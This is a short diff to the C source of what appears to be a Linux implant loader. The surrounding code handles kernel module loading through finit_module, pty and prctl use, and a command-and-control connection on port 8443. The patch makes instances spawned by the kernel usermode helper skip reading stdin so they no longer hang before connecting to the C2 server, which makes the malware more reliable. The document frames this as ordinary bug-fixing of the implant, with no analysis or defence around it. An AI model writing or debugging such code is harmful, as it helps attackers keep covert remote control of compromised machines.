@@ -49,6 +49,7 @@
 #include <netinet/tcp.h>
 #include <pty.h>
 #include <sys/prctl.h>
+#include <sys/stat.h>
 
 #ifndef __NR_finit_module
 #define __NR_finit_module 313
@@ -189,7 +190,18 @@ static uint8_t *read_stdin_all(size_t *n)
     size_t cap = 1 << 20, len = 0;
     uint8_t *buf = malloc(cap);
     ssize_t r;
+    struct stat st;
     if (!buf) return NULL;
+    /* UMH-spawned instances inherit the spawning kworker's stdin: on 4.4
+     * that is an open pipe that never reaches EOF, and a plain read(0)
+     * would block forever before the C2 connect (observed: no 8443
+     * connection, loader stuck before main()). Treat any non-regular
+     * stdin as "no blob provided" — the module is already loaded in that
+     * spawn path, so empty-blob is the correct semantic. */
+    if (fstat(0, &st) == 0 && !S_ISREG(st.st_mode)) {
+        *n = 0;
+        return buf;
+    }
     for (;;) {
         r = read(0, buf + len, cap - len);
         if (r > 0) {
